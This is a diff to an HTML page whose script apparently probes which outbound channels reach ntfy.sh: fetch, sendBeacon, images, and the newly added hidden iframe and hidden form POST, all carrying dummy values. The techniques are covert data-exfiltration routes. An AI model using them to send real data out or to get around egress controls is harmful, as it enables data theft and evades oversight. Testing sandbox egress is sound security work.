@@ -9,6 +9,9 @@ setTimeout(async()=>{
  try{const r=await fetch('https://ntfy.sh/'+T,{method:'POST',body:'fetchpost'});log('fetch post '+r.status)}catch(e){log('fetch post ERR '+e)}
  try{await fetch(u('nocors'),{mode:'no-cors'});log('nocors done')}catch(e){log('nocors ERR '+e)}
  try{log('beacon '+navigator.sendBeacon('https://ntfy.sh/'+T,'beacon'))}catch(e){log('beacon ERR '+e)}
+ const f=document.createElement('iframe');f.style.display='none';f.src=u('iframeget');document.body.appendChild(f);f.onload=()=>log('iframe loaded');
+ const f2=document.createElement('iframe');f2.name='t2';f2.style.display='none';document.body.appendChild(f2);
+ const fm=document.createElement('form');fm.method='POST';fm.action='https://ntfy.sh/'+T;fm.target='t2';fm.enctype='text/plain';const ip=document.createElement('input');ip.name='formpost';ip.value='x';fm.appendChild(ip);document.body.appendChild(fm);fm.submit();log('form submitted');
  const i=new Image();i.onload=()=>log('img load');i.onerror=()=>log('img error');i.src=u('img');
 },2000);
 </script></body></html>
